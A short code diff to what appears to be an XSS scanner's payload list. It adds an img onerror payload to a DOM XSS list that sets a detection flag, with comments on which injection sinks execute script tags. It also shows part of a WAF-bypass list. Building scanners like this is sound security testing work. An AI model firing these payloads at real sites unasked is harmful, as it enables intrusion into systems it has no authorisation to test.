@@ -29,9 +29,12 @@ WAF_BYPASS = [
     b64_iframe("alert(1)"),
 ]
 
-# DOM payload reliably fires + sets flag
+# DOM payloads set a flag that the browser pass reads back.
+# The <script> element runs in document.write sinks. A <script> inserted through
+# innerHTML does not run, so the second payload uses an event handler instead.
 DOM = [
     '<svg><script>window.__domxss=1</script></svg>',
+    '<img src=x onerror=window.__domxss=1>',
 ]
 
 ALL = REFLECTIVE + DOM
